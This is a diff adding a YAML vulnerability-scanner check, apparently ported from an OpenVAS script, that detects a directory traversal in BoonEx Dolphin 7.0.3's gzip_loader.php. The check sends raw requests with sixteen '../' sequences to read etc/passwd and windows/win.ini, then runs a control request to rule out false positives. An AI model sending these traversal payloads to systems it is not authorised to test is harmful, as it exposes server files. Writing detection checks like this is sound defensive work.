@@ -1,0 +1,131 @@
+# Dolphin (BoonEx) <= 7.0.3 — gzip_loader.php file parameter directory traversal
+#
+# gzip_loader.php?file=<path> of Dolphin 7.0.3 and earlier opens the named file without restricting it to the
+# scripts folder, so "../" sequences make it print any file the web server user can read.
+#
+# Detection (benign, read-only), per install folder (/dolphin, /Dolphin, web root): GET
+# /gzip_loader.php?file= followed by sixteen "../" and etc/passwd (then windows/win.ini), sent verbatim through
+# tcp_connect (an HTTP client would normalise the "../"). The file content in a 200 reply confirms the read.
+# A control request for an absent random file under the same traversal must not return a file signature, so a
+# server printing the same content on every request is not reported (fail-closed).
+# QoD 75 (response analysis).
+#
+# Source: Greenbone/OpenVAS NASL 2010/gb_dolphin_44620.nasl (OID 1.3.6.1.4.1.25623.1.0.100893, GPL-2.0-only).
+# The advisory also covers an SQL injection; only the traversal is probed here and no CVE is assigned.
+uid: 72c576f8-e4b1-4050-ae98-63274c27d74c
+name: "Dolphin gzip_loader.php directory traversal"
+description: |
+  BoonEx Dolphin 7.0.3 and earlier let gzip_loader.php open any file named in its file parameter, so
+  "../" sequences reach files outside the application. Under /dolphin, /Dolphin and the web root, the check
+  requests gzip_loader.php with sixteen "../" followed by etc/passwd, then windows/win.ini for Windows
+  servers, written verbatim on the request line. A root account line or the win.ini sections in a 200 reply
+  confirm the traversal. A control request for an absent random file under the same traversal must not
+  return a file signature, so a server that serves the same content on every request is not reported.
+  Only standard system files are read and nothing is written on the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [dolphin, boonex, php, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/44620"
+  # Greenbone/OpenVAS NASL: 2010/gb_dolphin_44620.nasl
+
+steps:
+  - id: init-hit-file
+    action: set_var
+    var_name: hit_file
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/dolphin", "/Dolphin", ""]
+
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {connected: false, banner: ""}
+
+  - id: init-winini-r
+    action: set_var
+    var_name: winini_r
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/gzip_loader.php?file=../../../../../../../../../../../../../../../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: passwd_r
+
+  - id: passwd-content
+    action: match
+    source: passwd_r.banner
+    pattern: "(?s)^HTTP/1\\.[01] 200\\b.*root:[^:\\r\\n]*:0:[01]:"
+    condition: "passwd_r.connected == true"
+    on_match:
+      set_vars:
+        hit_file: "etc/passwd"
+
+  - id: read-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/gzip_loader.php?file=../../../../../../../../../../../../../../../../windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: 'hit_file == "" && passwd_r.connected == true'
+    store_as: winini_r
+
+  - id: winini-content
+    action: match
+    source: winini_r.banner
+    pattern: "(?s)^HTTP/1\\.[01] 200\\b.*(; for 16-bit app support|\\[fonts\\])"
+    case_insensitive: true
+    condition: 'hit_file == "" && winini_r.connected == true'
+    on_match:
+      set_vars:
+        hit_file: "windows/win.ini"
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/gzip_loader.php?file=../../../../../../../../../../../../../../../../noctis-absent-{{oob_token}}/{{hit_file}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: 'hit_file != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.banner
+    pattern: "((?m:root:[^:\\r\\n]*:0:[01]:)|; for 16-bit app support|\\[fonts\\])"
+    case_insensitive: true
+    condition: 'hit_file != "" && ctrl_r.connected == true'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  - id: report
+    action: match
+    source: hit_file
+    pattern: "^(etc/passwd|windows/win\\.ini)$"
+    condition: 'hit_file != "" && ctrl_r.connected == true && type_of(ctrl_r.banner) == "string" && ctrl_r.banner != "" && ctrl_hit == false'
+    on_match:
+      finding:
+        title: "Dolphin gzip_loader.php directory traversal"
+        description: "gzip_loader.php under {{dir}} returned the content of {{hit_file}} when its file parameter held a ../ sequence, while the same request for an absent file did not. Any file the web server user can read can be read this way."
+        remediation: "Upgrade BoonEx Dolphin past 7.0.3, or remove gzip_loader.php or restrict it to the application's script folder."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/gzip_loader.php?file=(../ x16){{hit_file}} returned the file content; the control request for an absent file did not"
+      stop: true
